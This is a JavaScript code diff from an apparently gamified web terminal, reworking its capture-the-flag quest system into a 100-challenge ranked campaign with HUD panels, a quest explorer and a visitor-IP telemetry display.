-          printLine(`[USAGE] Submit active Quest flag ("flag <answer>") or CTF Layer ${ctfStageIdx + 1}/3 solution ("verify <answer>").`, 'warn');
+          printLine(`[USAGE] Submit active Quest flag ("flag <answer>") or Drill answer ("verify <answer>").`, 'warn');
           return;
         }
 
-        // 1. Check 5-Quest Progressive Campaign Flag Elevation FIRST!
-        if (activeQuest && !ctfQuestState.solvedQuests.includes(activeQuest.id) && activeQuest.answers.includes(attempt)) {
-          ctfQuestState.solvedQuests.push(activeQuest.id);
-          ctfQuestState.xp += activeQuest.xp;
-          ctfQuestState.rank = Math.max(ctfQuestState.rank, activeQuest.rankNum);
+        // 1. Check 100-Challenge Real-World CTF Campaign FIRST!
+        if (activeQuest && isQuestUnlocked(activeQuest) && activeQuest.answers.includes(attempt)) {
+          const alreadyDone = ctfQuestState.solvedQuests.includes(activeQuest.id);
+          const prevRank = ctfQuestState.rank;
+          if (!alreadyDone) {
+            ctfQuestState.solvedQuests.push(activeQuest.id);
+            ctfQuestState.xp += activeQuest.xp;
+            ctfQuestState.rank = Math.max(ctfQuestState.rank, computeCtfRank(ctfQuestState.solvedQuests.length, ctfQuestState.xp));
+          }
+          const rankedUp = ctfQuestState.rank > prevRank;
+          const nextQ = findNextUnsolvedQuest(activeQuest.tier, activeQuest.num) || findNextUnsolvedQuest('', activeQuest.num);
+          if (nextQ) ctfQuestState.activeQuestNum = nextQ.num;
           saveCtfQuestState();
           playHudSfx('tty-auth-ok');
-          reportTerminalProbe(cleaned, ctfQuestState.rank >= 3 ? 'CHALLENGE_SOLVED' : 'CHALLENGE_STAGE_CLEARED', {
+          reportTerminalProbe(cleaned, ctfQuestState.rank >= 3 && prevRank < 3 ? 'CHALLENGE_SOLVED' : 'CHALLENGE_STAGE_CLEARED', {
             challengeId: activeQuest.id,
             challengeTopic: activeQuest.title,
-            challengeStage: activeQuest.rankNum
+            challengeStage: ctfQuestState.rank
           });
-          printLine(`[QUEST CLEARED // ${activeQuest.id}] +${activeQuest.xp} XP! ELEVATED TO ${CTF_RANKS[ctfQuestState.rank]}!`, 'ok');
+          printLine(
+            alreadyDone
+              ? `[REPLAY VERIFIED // ${activeQuest.id}] Already solved (${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} • ${ctfQuestState.xp} XP).`
+              : `[QUEST CLEARED // ${activeQuest.id} • ${activeQuest.tierLabel}] +${activeQuest.xp} XP! (${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} Solved • ${ctfQuestState.xp}/${CTF_TOTAL_XP_POOL} XP)`,
+            'ok'
+          );
+          if (activeQuest.lesson) {
+            printLine(`[CAREER TAKEAWAY] ${activeQuest.lesson}`, 'sys');
+          }
+          if (rankedUp) {
+            const newDef = CTF_RANK_DEFS[ctfQuestState.rank];
+            printLine(`[★ RANK ELEVATION ★] Promoted to ${newDef.title}! Unlocked: ${newDef.unlock}`, 'ok');
+          }
           if (typeof syncCtfMultiHudSeals === 'function') syncCtfMultiHudSeals();
           if (typeof refreshCtfQuestHudPanel === 'function') refreshCtfQuestHudPanel();
-          if (activeQuest.rankNum === 3 && getTerminalRole() !== 'user') {
-            grantVisitorClearance('OP-03 Cleared — Rank 3 Sector Mirage Unlocked', true);
-          } else {
-            const nextQ = getActiveQuest();
-            if (nextQ && !ctfQuestState.solvedQuests.includes(nextQ.id)) {
-              printLine(`[NEXT OPERATION UNLOCKED // ${nextQ.id}] ${nextQ.title}`, 'access');
-              printLine(`OBJECTIVE: ${nextQ.objective}`, 'sys');
-            } else {
-              printLine('[★ LABYRINTH MASTER ACHIEVED ★] You conquered all 5 CTF Quests (1500/1500 XP)!', 'ok');
-            }
+          if (ctfQuestState.rank >= 3 && getTerminalRole() !== 'user') {
+            grantVisitorClearance('Rank 3 Achieved — Sector Mirage Unlocked', true);
+          } else if (nextQ) {
+            printLine(`[AUTO-HOP -> ${nextQ.id} // ${nextQ.tierLabel} • ${nextQ.domain} • +${nextQ.xp} XP] ${nextQ.title}`, 'access');
+            printLine(`TASK: ${nextQ.prompt}`, 'sys');
+            printLine('Tip: Solve this now ("flag <ans>") or jump anywhere via "hop <1-100>" / "quests".', 'dim');
+          } else if (ctfQuestState.solvedQuests.length >= CTF_QUEST_CHAIN.length) {
+            printLine('[★ GRANDMASTER WHITE-HAT ★] You conquered all 100/100 Real-World CTF Challenges (27,250 XP)!', 'ok');
           }
           return;
         }
 
-        // 2. Check 3-Layer 18-Module Randomized CTF Challenge!
+        // 2. Check 3-Layer 18-Module Randomized CTF Drill!
         if (ch.answers.includes(attempt)) {
           if (getTerminalRole() === 'user') {
             ctfQuestState.xp += 50;
+            ctfQuestState.rank = Math.max(ctfQuestState.rank, computeCtfRank(ctfQuestState.solvedQuests.length, ctfQuestState.xp));
             saveCtfQuestState();
             reportTerminalProbe(cleaned, 'CHALLENGE_SOLVED');
-            printLine(`[BONUS DRILL CLEARED // ${ch.id}] +50 Bonus XP! Rotate via "challenge next" or continue 5-Quest Campaign via "quests".`, 'ok');
+            printLine(`[BONUS DRILL CLEARED // ${ch.id}] +50 Bonus XP! Rotate via "challenge next" or continue 100-Quest Campaign via "hop next".`, 'ok');
             if (typeof syncCtfMultiHudSeals === 'function') syncCtfMultiHudSeals();
             return;
           }
@@ -4582,9 +4750,6 @@
             ctfStageIdx += 1;
             hintUsedThisLayer = false;
             printLine(`[SEAL ${clearedLayer}/3 BREACHED // ${ch.id}] +100 XP! Elevated to ${CTF_RANKS[ctfQuestState.rank]}...`, 'ok');
-            printLine(clearedLayer === 1
-              ? '[FS-LABYRINTH] Advancing to LAYER 2/3 (Network & Web Forensics). What hides behind Layer 3 may not be what you expect...'
-              : '[FS-LABYRINTH] Advancing to FINAL SEAL LAYER 3/3 (Kernel, Binary & DFIR Correlation). Prove your full capability.', 'sys');
             printActiveCtfChallenge();
             if (typeof refreshCtfQuestHudPanel === 'function') refreshCtfQuestHudPanel();
             return;
@@ -4602,7 +4767,7 @@
         }
         reportTerminalProbe(cleaned, 'CHALLENGE_FAILED');
         playHudSfx('tty-deny');
-        printLine(`[SEAL HELD] "${attempt}" did not match active Quest (${activeQuest?.id || 'OP-01'}) or ${ch.id}. Use "tools", "hint", or "quests".`, 'warn');
+        printLine(`[SEAL HELD] "${attempt}" did not match ${activeQuest?.id || 'CTF-001'} or ${ch.id}. Try "hint", "tools", or "hop next".`, 'warn');
         return;
       }
 
@@ -4655,20 +4820,16 @@
       if (cmd === 'help' && !terminalUnlocked) {
         const isVisitor = getTerminalRole() === 'user';
         playHudSfx('tty-exec');
-        printLine(isVisitor ? 'SECTOR MIRAGE & CTF ARENA DIRECTIVES (mirage@fs-os):' : 'LABYRINTH CTF ARENA DIRECTIVES (fs-os@tty0):', 'ok');
-        printLine('  quests         — View the 5-Quest CTF Progression Campaign & Rank Ladder (Rank 0 -> 5)', 'ok');
-        printLine('  ls / cat <f>   — Inspect virtual CTF evidence artifacts (briefing.txt, signal_01.hex...)', 'ok');
-        printLine('  tools          — List 14 built-in decoders (b64dec, hex2txt, xor, jwtdec, cidr, chmod, atbash...)', 'sys');
-        printLine('  challenge      — Draw a randomized 3-Layer Cybersecurity CTF drill (18 modules)', 'sys');
-        printLine('  flag / verify  — Submit Quest flag or Layer answer to elevate rank & unlock next quest', 'ok');
-        printLine('  hint / rank    — Request a cryptic nudge or inspect current XP & Clearance Rank', 'sys');
-        printLine('  ctf-hud        — Open/focus the 6-Panel Animated Multi-HUD CTF Matrix', 'sys');
+        printLine(isVisitor ? 'SECTOR MIRAGE & 100-QUEST CTF ARENA (mirage@fs-os):' : '100-QUEST CYBERSECURITY CTF ARENA (fs-os@tty0):', 'ok');
+        printLine('  quests [tier|page] — Browse all 100 real-world challenges (easy | normal | hard | elite)', 'ok');
+        printLine('  hop <1-100|next>   — Jump directly to any unlocked quest or hop to next unsolved task', 'ok');
+        printLine('  tracks / rank      — View all 10 cybersecurity domains, XP (27,250 pool) & Rank 0->9', 'ok');
+        printLine('  ls / cat <file>    — Inspect virtual CTF evidence files (briefing.txt, signal_01.hex...)', 'sys');
+        printLine('  tools              — List 14 built-in decoders (b64dec, hex2txt, xor, jwtdec, cidr, chmod...)', 'sys');
+        printLine('  flag <ans> / hint  — Submit solution for XP & Rank elevation, or request a skill hint', 'ok');
+        printLine('  challenge / ctf-hud — Draw 18 bonus hard drills or focus the 6-Panel Multi-HUD Matrix', 'sys');
         if (isVisitor) {
-          printLine('  vdisplay       — Open CyberDeckOS Virtual Display (Sector Mirage)', 'ok');
-          printLine('  cctv / anon    — Launch Live Public CCTV Matrix or Cyber Anonymous Mode', 'ok');
-          printLine('  browser / leak — Launch CyberBrowser v3.5 or 1-Click My Leak Check', 'ok');
-          printLine('  world          — Launch GOD\'S EYE 3D Orbital Earth & Live Maps', 'ok');
-          printLine('  logout         — Seal current Sector Mirage session', 'sys');
+          printLine('  vdisplay / cctv / anon / browser / leak / world / logout — Sector Mirage modules', 'ok');
         }
         printLine('  nav / status / clear / exit — Public GPS Navigator, terminal stats, or close deck', 'dim');
         return;
@@ -10636,11 +10797,11 @@
     let ctfDossierIdx = 0;
 
     const ctfSealPills = [
-      SEC.el('span', { className: 'cmd-ctf-seal-pill is-current', text: 'R1 // OP-01' }),
-      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'R2 // OP-02' }),
-      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'R3 // MIRAGE' }),
-      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'R4 // PHANTOM' }),
-      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'R5 // APEX' })
+      SEC.el('span', { className: 'cmd-ctf-seal-pill is-current', text: 'EASY 0/25' }),
+      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'NORM 0/30' }),
+      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'HARD 0/25' }),
+      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'ELITE 0/20' }),
+      SEC.el('span', { className: 'cmd-ctf-seal-pill', text: 'RANK 0/9' })
     ];
 
     const ctfTty1Body = SEC.el('div', { className: 'cmd-ctf-mini-term__body' });
@@ -10650,52 +10811,367 @@
     const ctfTty5Body = SEC.el('div', { className: 'cmd-ctf-mini-term__body' });
     const ctfTty6Body = SEC.el('div', { className: 'cmd-ctf-mini-term__body' });
 
-    const ctfMiniTerms = [
-      SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '1' }, [
-        SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
-          SEC.el('span', { text: 'TTY1 // 5-QUEST CTF LADDER' }),
-          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--ok', text: 'RANK 0 → RANK 5' })
-        ]),
-        ctfTty1Body
-      ]),
-      SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '2' }, [
-        SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
-          SEC.el('span', { text: 'TTY2 // 14-TOOL CTF PLAYBOOK' }),
-          SEC.el('span', { className: 'cmd-ctf-mini-term__tag', text: 'CLICK TO EXEC' })
-        ]),
-        ctfTty2Body
-      ]),
-      SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '3' }, [
-        SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
-          SEC.el('span', { text: 'TTY3 // LIVE LABYRINTH SENSOR' }),
-          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--crit', text: 'LIVE STREAM' })
-        ]),
-        SEC.el('div', { className: 'cmd-ctf-sweep-track' }, [SEC.el('div', { className: 'cmd-ctf-sweep-fill' })]),
-        ctfTty3Body
-      ]),
-      SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '4' }, [
-        SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
-          SEC.el('span', { text: 'TTY4 // SANDBOX EVIDENCE LAB' }),
-          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--warn', text: 'CLICK TO INSPECT' })
-        ]),
-        ctfTty4Body
-      ]),
-      SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '5' }, [
-        SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
-          SEC.el('span', { text: 'TTY5 // LIVE 18-DRILL DOSSIER' }),
-          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--ok', text: 'CRITICAL THINKER' })
-        ]),
-        SEC.el('div', { className: 'cmd-ctf-sweep-track' }, [SEC.el('div', { className: 'cmd-ctf-sweep-fill' })]),
-        ctfTty5Body
-      ]),
-      SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': '6' }, [
-        SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
-          SEC.el('span', { text: 'TTY6 // SECTOR MIRAGE & APEX' }),
-          SEC.el('span', { className: 'cmd-ctf-mini-term__tag cmd-ctf-mini-term__tag--crit', text: 'CLASSIFIED' })
-        ]),
-        ctfTty6Body
-      ])
+    // Live Visitor Telemetry State for Upper Multi-HUD Ribbon (100% public client/visitor info)
+    const ctfVisitorNet = {
+      ip: 'RESOLVING...',
+      loc: 'Detecting Region...',
+      isp: 'Checking Network...',
+      fetched: false
+    };
+    function getVisitorDeviceLabel() {
+      const ua = String(navigator.userAgent || '');
+      const os = /Windows/i.test(ua) ? 'Windows'
+        : /Android/i.test(ua) ? 'Android'
+        : /iPhone|iPad|iOS/i.test(ua) ? 'iOS'
+        : /Mac OS X/i.test(ua) ? 'macOS'
+        : /Linux/i.test(ua) ? 'Linux' : 'OS';
+      const br = /Edg\//i.test(ua) ? 'Edge'
+        : /Firefox\//i.test(ua) ? 'Firefox'
+        : /Chrome\//i.test(ua) ? 'Chrome'
+        : /Safari\//i.test(ua) ? 'Safari' : 'Browser';
+      return `${os} • ${br} • ${global.innerWidth}×${global.innerHeight}`;
+    }
+
+    const ctfStatPointsVal = SEC.el('span', { className: 'cmd-ctf-stat-cell__v cmd-ctf-stat-cell__v--ok', text: '0 / 27,250 XP' });
+    const ctfStatPointsSub = SEC.el('span', { className: 'cmd-ctf-stat-cell__sub', text: 'SOLVED: 0/100 CHALLENGES' });
+    const ctfStatXpFill = SEC.el('div', { className: 'cmd-ctf-xp-fill' });
+
+    const ctfStatPhaseVal = SEC.el('span', { className: 'cmd-ctf-stat-cell__v cmd-ctf-stat-cell__v--warn', text: 'PHASE 1 // EASY TIER' });
+    const ctfStatPhaseSub = SEC.el('span', { className: 'cmd-ctf-stat-cell__sub', text: 'RANK 0 // RECRUIT' });
+
+    const ctfStatActiveVal = SEC.el('span', { className: 'cmd-ctf-stat-cell__v', text: 'CTF-001 [EASY] +100XP' });
+    const ctfStatActiveSub = SEC.el('span', { className: 'cmd-ctf-stat-cell__sub', text: 'Click to inspect active quest in TTY0' });
+
+    const ctfStatIpVal = SEC.el('span', { className: 'cmd-ctf-stat-cell__v', text: 'IP: RESOLVING...' });
+    const ctfStatIpSub = SEC.el('span', { className: 'cmd-ctf-stat-cell__sub', text: getVisitorDeviceLabel() });
+
+    const ctfDockToggleBtns = [];
+    const ctfMiniTerms = [];
+    const ctfPanelDefs = [
+      { slot: 1, key: 'TTY1', title: 'TTY1 // 100-QUEST CTF LADDER', tag: 'RANK 0 → RANK 9', tagCls: 'cmd-ctf-mini-term__tag--ok', body: ctfTty1Body, sweep: false },
+      { slot: 2, key: 'TTY2', title: 'TTY2 // TIER HOP & 14 CLI TOOLS', tag: 'CLICK TO EXEC', tagCls: '', body: ctfTty2Body, sweep: false },
+      { slot: 3, key: 'TTY3', title: 'TTY3 // LIVE LABYRINTH SENSOR', tag: 'LIVE STREAM', tagCls: 'cmd-ctf-mini-term__tag--crit', body: ctfTty3Body, sweep: true },
+      { slot: 4, key: 'TTY4', title: 'TTY4 // SANDBOX EVIDENCE LAB', tag: 'CLICK TO INSPECT', tagCls: 'cmd-ctf-mini-term__tag--warn', body: ctfTty4Body, sweep: false },
+      { slot: 5, key: 'TTY5', title: 'TTY5 // ACTIVE QUEST & CLI LAB', tag: '27,250 XP POOL', tagCls: 'cmd-ctf-mini-term__tag--ok', body: ctfTty5Body, sweep: true },
+      { slot: 6, key: 'TTY6', title: 'TTY6 // 10-RANK CAREER PATH', tag: 'UPSKILL', tagCls: 'cmd-ctf-mini-term__tag--crit', body: ctfTty6Body, sweep: false }
     ];
+
+    function syncDockButtonStates() {
+      ctfMiniTerms.forEach((panel, idx) => {
+        const btn = ctfDockToggleBtns[idx];
+        if (!btn) return;
+        const isHidden = panel.classList.contains('is-hidden-slot');
+        btn.classList.toggle('is-on', !isHidden);
+        btn.classList.toggle('is-off', isHidden);
+        btn.setAttribute('aria-pressed', String(!isHidden));
+      });
+    }
+
+    function setPanelHidden(idx, hide) {
+      const panel = ctfMiniTerms[idx];
+      if (!panel) return;
+      if (hide) panel.classList.remove('is-popout');
+      panel.classList.toggle('is-hidden-slot', hide);
+      if (!hide) panel.classList.add('is-popped');
+      playHudSfx('tty-key');
+      syncDockButtonStates();
+    }
+
+    function togglePanelPopout(idx) {
+      const panel = ctfMiniTerms[idx];
+      if (!panel) return;
+      const willPop = !panel.classList.contains('is-popout');
+      ctfMiniTerms.forEach((p) => p.classList.remove('is-popout'));
+      if (ctfExplorerPopEl) ctfExplorerPopEl.classList.add('is-hidden');
+      if (willPop) {
+        panel.classList.remove('is-collapsed', 'is-hidden-slot');
+        panel.classList.add('is-popped', 'is-popout');
+      }
+      playHudSfx(willPop ? 'open' : 'close');
+      syncDockButtonStates();
+    }
+
+    ctfPanelDefs.forEach((pdef, idx) => {
+      const collapseBtn = SEC.el('button', {
+        type: 'button',
+        className: 'cmd-ctf-win-btn',
+        text: '−',
+        'aria-label': `Collapse or expand ${pdef.key}`,
+        title: `Collapse / Expand ${pdef.key}`,
+        onClick: () => {
+          const panel = ctfMiniTerms[idx];
+          if (!panel) return;
+          panel.classList.remove('is-popout');
+          const next = !panel.classList.contains('is-collapsed');
+          panel.classList.toggle('is-collapsed', next);
+          collapseBtn.textContent = next ? '+' : '−';
+          playHudSfx('tty-key');
+        }
+      });
+      const popBtn = SEC.el('button', {
+        type: 'button',
+        className: 'cmd-ctf-win-btn',
+        text: '⤢',
+        'aria-label': `Pop out or dock ${pdef.key}`,
+        title: `Pop-Out / Dock ${pdef.key}`,
+        onClick: () => togglePanelPopout(idx)
+      });
+      const hideBtn = SEC.el('button', {
+        type: 'button',
+        className: 'cmd-ctf-win-btn cmd-ctf-win-btn--close',
+        text: '×',
+        'aria-label': `Hide ${pdef.key}`,
+        title: `Hide ${pdef.key} (unhide from upper dock)`,
+        onClick: () => setPanelHidden(idx, true)
+      });
+
+      const children = [
+        SEC.el('div', { className: 'cmd-ctf-mini-term__bar' }, [
+          SEC.el('span', { text: pdef.title }),
+          SEC.el('div', { className: 'cmd-ctf-mini-term__right' }, [
+            SEC.el('span', { className: `cmd-ctf-mini-term__tag${pdef.tagCls ? ` ${pdef.tagCls}` : ''}`, text: pdef.tag }),
+            collapseBtn,
+            popBtn,
+            hideBtn
+          ])
+        ])
+      ];
+      if (pdef.sweep) {
+        children.push(SEC.el('div', { className: 'cmd-ctf-sweep-track' }, [SEC.el('div', { className: 'cmd-ctf-sweep-fill' })]));
+      }
+      children.push(pdef.body);
+      const panelEl = SEC.el('article', { className: 'cmd-ctf-mini-term', 'data-hud-slot': String(pdef.slot) }, children);
+      panelEl._collapseBtn = collapseBtn;
+      ctfMiniTerms.push(panelEl);
+
+      const dockBtn = SEC.el('button', {
+        type: 'button',
+        className: 'cmd-ctf-dock-btn is-on',
+        text: pdef.key,
+        'aria-pressed': 'true',
+        title: `Show / Hide ${pdef.key}`,
+        onClick: () => setPanelHidden(idx, !ctfMiniTerms[idx].classList.contains('is-hidden-slot'))
+      });
+      ctfDockToggleBtns.push(dockBtn);
+    });
+
+    // Interactive Pop-Out 100-Quest Explorer Modal inside Multi-HUD Stage
+    let ctfExplorerFilter = 'all';
+    const ctfExplorerListEl = SEC.el('div', { className: 'cmd-ctf-explorer-list' });
+    const ctfExplorerFilterBtns = [];
+    function renderCtfExplorerModal() {
+      ctfExplorerListEl.textContent = '';
+      const solvedSet = new Set(ctfQuestState.solvedQuests);
+      const active = getActiveQuest();
+      const filtered = ctfExplorerFilter === 'all'
+        ? CTF_QUEST_CHAIN
+        : CTF_QUEST_CHAIN.filter((q) => q.tier === ctfExplorerFilter);
+      filtered.forEach((q) => {
+        const solved = solvedSet.has(q.id);
+        const unlocked = isQuestUnlocked(q);
+        const isAct = active && active.id === q.id;
+        const item = SEC.el('button', {
+          type: 'button',
+          className: `cmd-ctf-qitem${solved ? ' is-solved' : ''}${isAct ? ' is-active' : ''}`,
+          disabled: !unlocked,
+          onClick: () => {
+            if (ctfExplorerPopEl) ctfExplorerPopEl.classList.add('is-hidden');
+            runFromHudChip(`hop ${q.num}`);
+          }
+        }, [
+          SEC.el('div', { className: 'cmd-ctf-qitem__top' }, [
+            SEC.el('span', { text: `${solved ? '✓' : (unlocked ? (isAct ? '►' : '○') : '🔒')} ${q.id} [${q.tierLabel}]` }),
+            SEC.el('span', { text: unlocked ? `+${q.xp} XP` : `RANK ${q.reqRank}+` })
+          ]),
+          SEC.el('div', { className: 'cmd-ctf-qitem__title', text: q.title }),
+          SEC.el('div', { className: 'cmd-ctf-qitem__meta', text: `${q.domain} • Tool: ${q.toolHint || 'analysis'}` })
+        ]);
+        ctfExplorerListEl.appendChild(item);
+      });
+      ctfExplorerFilterBtns.forEach((b) => {
+        b.classList.toggle('is-on', b.getAttribute('data-qtier') === ctfExplorerFilter);
+      });
+    }
+
+    ['all', 'easy', 'normal', 'hard', 'elite'].forEach((tierKey) => {
+      ctfExplorerFilterBtns.push(SEC.el('button', {
+        type: 'button',
+        className: `cmd-ctf-dock-btn${tierKey === 'all' ? ' is-on' : ''}`,
+        'data-qtier': tierKey,
+        text: tierKey === 'all' ? 'ALL 100' : tierKey.toUpperCase(),
+        onClick: () => {
+          ctfExplorerFilter = tierKey;
+          renderCtfExplorerModal();
+        }
+      }));
+    });
+
+    const ctfExplorerPopEl = SEC.el('div', { className: 'cmd-ctf-explorer-pop is-hidden', role: 'dialog', 'aria-label': '100-Challenge Quest Explorer' }, [
+      SEC.el('div', { className: 'cmd-ctf-explorer-head' }, [
+        SEC.el('span', { text: '100-CHALLENGE CYBERSECURITY QUEST EXPLORER // CLICK ANY UNLOCKED QUEST TO HOP' }),
+        SEC.el('div', { className: 'cmd-ctf-dock-group' }, [
+          ...ctfExplorerFilterBtns,
+          SEC.el('button', {
+            type: 'button',
+            className: 'cmd-ctf-dock-btn cmd-ctf-dock-btn--accent',
+            text: 'CLOSE ×',
+            onClick: () => ctfExplorerPopEl.classList.add('is-hidden')
+          })
+        ])
+      ]),
+      ctfExplorerListEl
+    ]);
+
+    function updateUpperOpsTelemetry() {
+      const solved = ctfQuestState.solvedQuests.length;
+      const xpPct = Math.min(100, Math.round((ctfQuestState.xp / Math.max(1, CTF_TOTAL_XP_POOL)) * 100));
+      const curRankDef = CTF_RANK_DEFS[ctfQuestState.rank] || CTF_RANK_DEFS[0];
+      const phaseLabel = ctfQuestState.rank >= 9 ? 'PHASE 5 // GRANDMASTER'
+        : ctfQuestState.rank >= 6 ? 'PHASE 4 // ELITE TIER'
+        : ctfQuestState.rank >= 4 ? 'PHASE 3 // HARD TIER'
+        : ctfQuestState.rank >= 2 ? 'PHASE 2 // NORMAL TIER'
+        : 'PHASE 1 // EASY TIER';
+      const active = getActiveQuest();
+
+      ctfStatPointsVal.textContent = `${ctfQuestState.xp.toLocaleString()} / ${CTF_TOTAL_XP_POOL.toLocaleString()} XP (${xpPct}%)`;
+      ctfStatPointsSub.textContent = `SOLVED: ${solved}/${CTF_QUEST_CHAIN.length} CHALLENGES`;
+      ctfStatXpFill.style.width = `${xpPct}%`;
+
+      ctfStatPhaseVal.textContent = phaseLabel;
+      ctfStatPhaseSub.textContent = curRankDef.title;
+
+      if (active) {
+        ctfStatActiveVal.textContent = `${active.id} [${active.tierLabel}] +${active.xp}XP`;
+        ctfStatActiveSub.textContent = `${active.title} • ${active.domain}`;
+      }
+
+      if (vAnonState && vAnonState.active) {
+        ctfStatIpVal.textContent = `IP: ${vAnonState.maskedIp} [ANON]`;
+        ctfStatIpSub.textContent = `${vAnonState.exitLabel} • ${getVisitorDeviceLabel()}`;
+      } else {
+        const holoNet = global.FS_HOLO && typeof global.FS_HOLO.getNetworkState === 'function'
+          ? global.FS_HOLO.getNetworkState()
+          : null;
+        const ipTxt = (holoNet && holoNet.viewerIp && holoNet.viewerIp !== 'Protected')
+          ? holoNet.viewerIp
+          : ctfVisitorNet.ip;
+        const locTxt = (holoNet && holoNet.viewerLocation)
+          ? holoNet.viewerLocation
+          : ctfVisitorNet.loc;
+        const ispTxt = (holoNet && holoNet.viewerIsp)
+          ? holoNet.viewerIsp
+          : ctfVisitorNet.isp;
+        ctfStatIpVal.textContent = `IP: ${ipTxt}`;
+        ctfStatIpSub.textContent = `${locTxt} • ${ispTxt} • ${getVisitorDeviceLabel()}`;
+      }
+    }
+
+    function hydrateVisitorIpTelemetry() {
+      if (ctfVisitorNet.fetched) {
+        updateUpperOpsTelemetry();
+        return;
+      }
+      ctfVisitorNet.fetched = true;
+      fetch('https://ipwho.is/', { cache: 'no-store' })
+        .then((r) => (r.ok ? r.json() : null))
+        .then((d) => {
+          if (d && d.success && d.ip) {
+            ctfVisitorNet.ip = String(d.ip);
+            ctfVisitorNet.loc = [d.city, d.country_code].filter(Boolean).join(', ') || 'Global Node';
+            ctfVisitorNet.isp = String((d.connection && (d.connection.isp || d.connection.org)) || 'Public ISP').slice(0, 26);
+          } else {
+            ctfVisitorNet.ip = 'Edge Protected';
+            ctfVisitorNet.loc = Intl.DateTimeFormat().resolvedOptions().timeZone || 'UTC';
+            ctfVisitorNet.isp = navigator.onLine ? 'Online Node' : 'Offline';
+          }
+          updateUpperOpsTelemetry();
+        })
+        .catch(() => {
+          ctfVisitorNet.ip = 'Edge Protected';
+          ctfVisitorNet.loc = Intl.DateTimeFormat().resolvedOptions().timeZone || 'UTC';
+          ctfVisitorNet.isp = navigator.onLine ? 'Online Node' : 'Offline';
+          updateUpperOpsTelemetry();
+        });
+    }
+
+    const ctfOpsRibbonEl = SEC.el('section', { className: 'cmd-ctf-ops-ribbon', 'aria-label': 'Live Visitor Progress, Phase Stage, Points and Network Telemetry' }, [
+      SEC.el('div', { className: 'cmd-ctf-ops-metrics' }, [
+        SEC.el('div', { className: 'cmd-ctf-stat-cell' }, [
+          SEC.el('span', { className: 'cmd-ctf-stat-cell__k', text: 'POINTS & PROGRESS' }),
+          ctfStatPointsVal,
+          ctfStatPointsSub,
+          SEC.el('div', { className: 'cmd-ctf-xp-track' }, [ctfStatXpFill])
+        ]),
+        SEC.el('div', { className: 'cmd-ctf-stat-cell' }, [
+          SEC.el('span', { className: 'cmd-ctf-stat-cell__k', text: 'PHASE STAGE & RANK' }),
+          ctfStatPhaseVal,
+          ctfStatPhaseSub
+        ]),
+        SEC.el('button', {
+          type: 'button',
+          className: 'cmd-ctf-stat-cell cmd-ctf-stat-cell--clickable',
+          title: 'Click to view active quest brief in TTY0',
+          onClick: () => runFromHudChip('quest')
+        }, [
+          SEC.el('span', { className: 'cmd-ctf-stat-cell__k', text: 'CURRENT ACTIVE QUEST' }),
+          ctfStatActiveVal,
+          ctfStatActiveSub
+        ]),
+        SEC.el('div', { className: 'cmd-ctf-stat-cell' }, [
+          SEC.el('span', { className: 'cmd-ctf-stat-cell__k', text: 'VISITOR NODE // IP TELEMETRY' }),
+          ctfStatIpVal,
+          ctfStatIpSub
+        ])
+      ]),
+      SEC.el('div', { className: 'cmd-ctf-dock-bar' }, [
+        SEC.el('div', { className: 'cmd-ctf-dock-group' }, [
+          SEC.el('span', { className: 'cmd-ctf-dock-lbl', text: 'HUD PANELS:' }),
+          ...ctfDockToggleBtns
+        ]),
+        SEC.el('div', { className: 'cmd-ctf-dock-group' }, [
+          SEC.el('button', {
+            type: 'button',
+            className: 'cmd-ctf-dock-btn cmd-ctf-dock-btn--accent',
+            text: '100-QUEST EXPLORER ⤢',
+            onClick: () => {
+              ctfMiniTerms.forEach((p) => p.classList.remove('is-popout'));
+              renderCtfExplorerModal();
+              ctfExplorerPopEl.classList.toggle('is-hidden');
+              playHudSfx('open');
+            }
+          }),
+          SEC.el('button', {
+            type: 'button',
+            className: 'cmd-ctf-dock-btn',
+            text: 'EXPAND ALL',
+            onClick: () => {
+              ctfMiniTerms.forEach((p) => {
+                p.classList.remove('is-collapsed', 'is-hidden-slot', 'is-popout');
+                p.classList.add('is-popped');
+                if (p._collapseBtn) p._collapseBtn.textContent = '−';
+              });
+              ctfExplorerPopEl.classList.add('is-hidden');
+              syncDockButtonStates();
+              playHudSfx('tty-exec');
+            }
+          }),
+          SEC.el('button', {
+            type: 'button',
+            className: 'cmd-ctf-dock-btn',
+            text: 'COLLAPSE ALL',
+            onClick: () => {
+              ctfMiniTerms.forEach((p) => {
+                p.classList.remove('is-popout');
+                p.classList.add('is-collapsed');
+                if (p._collapseBtn) p._collapseBtn.textContent = '+';
+              });
+              ctfExplorerPopEl.classList.add('is-hidden');
+              playHudSfx('tty-key');
+            }
+          })
+        ])
+      ])
+    ]);
 
     const ctfMobileBackBtn = SEC.el('button', {
       type: 'button',
@@ -10707,16 +11183,18 @@
     const ctfHudStageEl = SEC.el('section', {
       id: 'cmd-ctf-hud-stage',
       className: 'cmd-ctf-hud-stage',
-      'aria-label': 'Interactive 6-Panel Multi-HUD CTF Labyrinth Mechanics and Live Guide'
